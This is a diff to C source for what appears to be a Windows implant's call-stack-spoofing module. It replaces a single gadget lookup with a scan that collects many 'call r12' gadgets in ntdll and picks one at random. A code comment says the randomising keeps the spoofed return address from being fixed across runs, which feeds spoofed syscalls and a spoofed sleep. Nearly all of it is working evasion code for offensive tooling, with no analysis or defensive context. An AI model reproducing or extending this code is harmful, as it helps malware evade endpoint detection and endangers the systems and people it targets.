@@ -10,20 +10,27 @@
 #include "callstack.h"
 #include <string.h>
 
-static PVOID g_pGadget = NULL;
+#define MAX_GADGETS 32
 
-// Scan executable sections of a module for a byte pattern.
-static PVOID FindGadget(PBYTE pModule, const BYTE* pPattern, SIZE_T nPatternLen) {
-    if (!pModule || !pPattern || nPatternLen == 0) return NULL;
+static PVOID g_pGadget = NULL;
+static PVOID g_pGadgets[MAX_GADGETS];
+static DWORD g_dwGadgetCount = 0;
+
+// Scan executable sections of a module for a byte pattern, collecting up to
+// dwMax matches.
+static DWORD FindGadgets(PBYTE pModule, const BYTE* pPattern, SIZE_T nPatternLen,
+                         PVOID* pOut, DWORD dwMax) {
+    if (!pModule || !pPattern || nPatternLen == 0 || !pOut || dwMax == 0) return 0;
 
     PIMAGE_DOS_HEADER pDos = (PIMAGE_DOS_HEADER)pModule;
-    if (pDos->e_magic != IMAGE_DOS_SIGNATURE) return NULL;
+    if (pDos->e_magic != IMAGE_DOS_SIGNATURE) return 0;
 
     PIMAGE_NT_HEADERS pNt = (PIMAGE_NT_HEADERS)(pModule + pDos->e_lfanew);
-    if (pNt->Signature != IMAGE_NT_SIGNATURE) return NULL;
+    if (pNt->Signature != IMAGE_NT_SIGNATURE) return 0;
 
+    DWORD dwFound = 0;
     PIMAGE_SECTION_HEADER pSec = IMAGE_FIRST_SECTION(pNt);
-    for (INT i = 0; i < pNt->FileHeader.NumberOfSections; i++) {
+    for (INT i = 0; i < pNt->FileHeader.NumberOfSections && dwFound < dwMax; i++) {
         if (!(pSec[i].Characteristics & IMAGE_SCN_MEM_EXECUTE)) continue;
 
         PBYTE   pBase = pModule + pSec[i].VirtualAddress;
@@ -32,11 +39,12 @@ static PVOID FindGadget(PBYTE pModule, const BYTE* pPattern, SIZE_T nPatternLen)
 
         for (SIZE_T j = 0; j <= nSize - nPatternLen; j++) {
             if (!memcmp(pBase + j, pPattern, nPatternLen)) {
-                return (PVOID)(pBase + j);
+                pOut[dwFound++] = (PVOID)(pBase + j);
+                if (dwFound >= dwMax) break;
             }
         }
     }
-    return NULL;
+    return dwFound;
 }
 
 BOOL InitCallStackSpoofing(VOID) {
@@ -45,11 +53,16 @@ BOOL InitCallStackSpoofing(VOID) {
     PBYTE pNtdll = (PBYTE)GetModuleHandleA("ntdll.dll");
     if (!pNtdll) return FALSE;
 
-    // "call r12" = 41 FF D4
+    // "call r12" = 41 FF D4; collect candidates and pick one at random so the
+    // return address is not a fixed gadget across runs.
     BYTE gadget[] = { 0x41, 0xFF, 0xD4 };
-    g_pGadget = FindGadget(pNtdll, gadget, sizeof(gadget));
+    g_dwGadgetCount = FindGadgets(pNtdll, gadget, sizeof(gadget), g_pGadgets, MAX_GADGETS);
+    if (g_dwGadgetCount == 0) return FALSE;
+
+    DWORD dwPick = (GetTickCount() ^ (DWORD)((ULONG_PTR)pNtdll >> 4)) % g_dwGadgetCount;
+    g_pGadget = g_pGadgets[dwPick];
     qSpoofGadget = g_pGadget;   // enables spoofed stacks in RunSyscall
-    return g_pGadget != NULL;
+    return TRUE;
 }
 
 VOID SpoofedSleep(DWORD dwMs) {
